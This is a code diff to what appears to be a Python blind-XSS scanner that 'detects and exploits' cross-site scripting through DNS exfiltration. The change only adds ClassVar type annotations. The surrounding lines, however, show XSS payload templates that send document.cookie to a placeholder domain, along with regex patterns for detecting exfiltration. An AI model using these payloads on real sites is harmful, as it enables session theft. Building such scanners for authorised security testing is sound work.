@@ -8,7 +8,7 @@ Detects and exploits XSS via DNS exfiltration:
 """
 
 import re
-from typing import Dict, List
+from typing import ClassVar, Dict, List
 from dataclasses import dataclass
 from enum import Enum
 
@@ -39,7 +39,7 @@ class DNSBlindXSSDetector:
     """
 
     # DNS exfiltration payload templates
-    DNS_PAYLOADS = {
+    DNS_PAYLOADS: ClassVar = {
         DNSExfiltrationMethod.SUBDOMAIN: [
             "<script>new Image().src='http://{data}.{domain}/'</script>",
             "<img src=x onerror=\"new Image().src='http://'+document.cookie+'.{domain}/'\">",
@@ -61,7 +61,7 @@ class DNSBlindXSSDetector:
     }
 
     # Blind XSS detection patterns
-    BLIND_PATTERNS = [
+    BLIND_PATTERNS: ClassVar = [
         r'new\s+Image\s*\(\s*\)\.src\s*=\s*["\'][^"\']*[?&]',
         r'fetch\s*\([^)]*["\'][^"\']*[?&]',
         r'XMLHttpRequest.*open.*["\'][^"\']*[?&]',
@@ -70,7 +70,7 @@ class DNSBlindXSSDetector:
     ]
 
     # Data exfiltration patterns
-    EXFILTRATION_PATTERNS = [
+    EXFILTRATION_PATTERNS: ClassVar = [
         r'document\.cookie',
         r'localStorage\.getItem',
         r'sessionStorage\.getItem',
